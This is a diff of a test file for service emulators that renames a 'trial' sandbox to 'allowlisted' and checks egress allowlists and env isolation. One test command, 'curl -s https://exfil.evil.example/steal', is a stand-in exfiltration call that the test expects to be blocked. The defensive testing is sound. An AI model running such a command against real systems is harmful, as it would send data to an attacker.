@@ -1,4 +1,4 @@
-// spec/billing/index.md, "Story: Choose a plan"; spec/containers/index.md, "Story: Start working in seconds"; spec/containers/index.md, "Story: Clean up after me"
+// spec/models/index.md, "Story: Record every model call"; spec/containers/index.md, "Story: Start working in seconds"; spec/containers/index.md, "Story: Clean up after me"
 import { assert, it } from "@effect/vitest"
 import { NAMESPACE_HEADER, Twins, startTwins } from "../src/index.ts"
 import { llmTwinKeys } from "../src/llm.vibe"
@@ -67,7 +67,7 @@ effect function waitFor<A>(probe: () => A!unknown, done: (value: A) => boolean) 
   return try probe()
 }
 
-it.live(`LLM emulator serves Anthropic, OpenAI/xAI/Meta, and Gemini JSON+SSE+tool_use with deterministic token metering, strict scripting, namespace isolation, and FaultArmory (spec/billing/index.md, "Story: Choose a plan")`, () => effect {
+it.live(`LLM emulator serves Anthropic, OpenAI/xAI/Meta, and Gemini JSON+SSE+tool_use with deterministic token metering, strict scripting, namespace isolation, and FaultArmory (spec/models/index.md, "Story: Record every model call")`, () => effect {
   provide startTwins(["llm", "clock"]) {
     const { endpoints } = try Twins
     const llm = endpoints.llm
@@ -262,7 +262,7 @@ it.live(`LLM emulator serves Anthropic, OpenAI/xAI/Meta, and Gemini JSON+SSE+too
   }
 })
 
-it.live(`Boat emulator isolates namespaces and subprocesses, forks with idempotency and start caps, extends TTL, manages saved snapshots, and enforces Trial egress allowlists and noEnv (spec/containers/index.md, "Story: Start working in seconds"; spec/containers/index.md, "Story: Clean up after me")`, () => effect {
+it.live(`Boat emulator isolates namespaces and subprocesses, forks with idempotency and start caps, extends TTL, manages saved snapshots, and enforces egress allowlists and noEnv (spec/containers/index.md, "Story: Start working in seconds"; spec/containers/index.md, "Story: Clean up after me")`, () => effect {
   provide startTwins(["boat", "clock"]) {
     const { endpoints } = try Twins
     const boat = endpoints.boat
@@ -371,26 +371,26 @@ it.live(`Boat emulator isolates namespaces and subprocesses, forks with idempote
     try promise(() => http("POST", `${origin}/__control/boat/script`, { headers: nsB, body: { startsPerDay: 20, accountEnv: { ACCOUNT_SECRET: "top-secret-token" } } }))
     const normalBox = try promise(() => http("POST", `${boat}/sandboxes`, { headers: nsB, body: { name: "normal-box", env: { USER_VAR: "ok" } } }))
     const normalId: string = normalBox.json.sandbox.id
-    const trialBox = try promise(() => http("POST", `${boat}/sandboxes`, {
+    const allowlistedBox = try promise(() => http("POST", `${boat}/sandboxes`, {
       headers: nsB,
       body: {
-        name: "trial-box",
+        name: "allowlisted-box",
         noEnv: true,
         env: { IGNORED_VAR: "nope" },
         network: { mode: "allowlist", allow: ["registry.npmjs.org", "*.github.com"] },
       },
     }))
-    const trialId: string = trialBox.json.sandbox.id
+    const allowlistedId: string = allowlistedBox.json.sandbox.id
     try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${normalId}`, { headers: nsB })), (r) => r.json.sandbox.state === "ready")
-    try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${trialId}`, { headers: nsB })), (r) => r.json.sandbox.state === "ready")
+    try waitFor(() => promise(() => http("GET", `${boat}/sandboxes/${allowlistedId}`, { headers: nsB })), (r) => r.json.sandbox.state === "ready")
 
     const normalSecret = try promise(() => http("POST", `${boat}/sandboxes/${normalId}/commands`, { headers: nsB, body: { command: "printf '%s:%s' \"${ACCOUNT_SECRET:-unset}\" \"${USER_VAR:-unset}\"" } }))
-    const trialSecret = try promise(() => http("POST", `${boat}/sandboxes/${trialId}/commands`, { headers: nsB, body: { command: "printf '%s:%s:%s' \"${ACCOUNT_SECRET:-unset}\" \"${IGNORED_VAR:-unset}\" \"${BOAT_NO_ENV:-0}\"" } }))
-    const allowedCheck = try promise(() => http("POST", `${boat}/sandboxes/${trialId}/egress-check`, { headers: nsB, body: { url: "https://api.github.com/repos/acme/app" } }))
-    const blockedCheck = try promise(() => http("POST", `${boat}/sandboxes/${trialId}/egress-check`, { headers: nsB, body: { host: "evil.example" } }))
-    const allowedCmd = try promise(() => http("POST", `${boat}/sandboxes/${trialId}/commands`, { headers: nsB, body: { command: "echo https://registry.npmjs.org/effect" } }))
-    const blockedCmd = try promise(() => http("POST", `${boat}/sandboxes/${trialId}/commands`, { headers: nsB, body: { command: "curl -s https://exfil.evil.example/steal" } }))
-    const egressLogs = try promise(() => http("GET", `${boat}/sandboxes/${trialId}/egress-logs`, { headers: nsB }))
+    const allowlistedSecret = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/commands`, { headers: nsB, body: { command: "printf '%s:%s:%s' \"${ACCOUNT_SECRET:-unset}\" \"${IGNORED_VAR:-unset}\" \"${BOAT_NO_ENV:-0}\"" } }))
+    const allowedCheck = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/egress-check`, { headers: nsB, body: { url: "https://api.github.com/repos/acme/app" } }))
+    const blockedCheck = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/egress-check`, { headers: nsB, body: { host: "evil.example" } }))
+    const allowedCmd = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/commands`, { headers: nsB, body: { command: "echo https://registry.npmjs.org/effect" } }))
+    const blockedCmd = try promise(() => http("POST", `${boat}/sandboxes/${allowlistedId}/commands`, { headers: nsB, body: { command: "curl -s https://exfil.evil.example/steal" } }))
+    const egressLogs = try promise(() => http("GET", `${boat}/sandboxes/${allowlistedId}/egress-logs`, { headers: nsB }))
 
     try promise(() => ctrlA.armFault({ method: "GET", path: "/boat/sandboxes", status: 503, remaining: 1 }))
     const faultedListA = try promise(() => http("GET", `${boat}/sandboxes`, { headers: nsA }))
@@ -400,7 +400,7 @@ it.live(`Boat emulator isolates namespaces and subprocesses, forks with idempote
     const aDeadAfterReset = try waitFor(() => succeed(alive(pidA)), (isUp) => !isUp)
     try same(
       {
-        env: [normalSecret.json.stdout, trialSecret.json.stdout, trialBox.json.sandbox.noEnv, trialBox.json.sandbox.network.mode],
+        env: [normalSecret.json.stdout, allowlistedSecret.json.stdout, allowlistedBox.json.sandbox.noEnv, allowlistedBox.json.sandbox.network.mode],
         egressChecks: [allowedCheck.status, allowedCheck.json.allowed, blockedCheck.status, blockedCheck.json.code, String(blockedCheck.json.reason).includes("evil.example")],
         egressCmds: [allowedCmd.json.success, blockedCmd.json.success, blockedCmd.json.exitCode, blockedCmd.json.egressBlocked, blockedCmd.json.blockedHost, String(blockedCmd.json.stderr).includes("not in allowlist")],
         egressLogSummary: [egressLogs.status, (egressLogs.json.logs as ReadonlyArray<{ readonly allowed: boolean }>).length, (egressLogs.json.logs as ReadonlyArray<{ readonly allowed: boolean }>).filter((l) => !l.allowed).length],
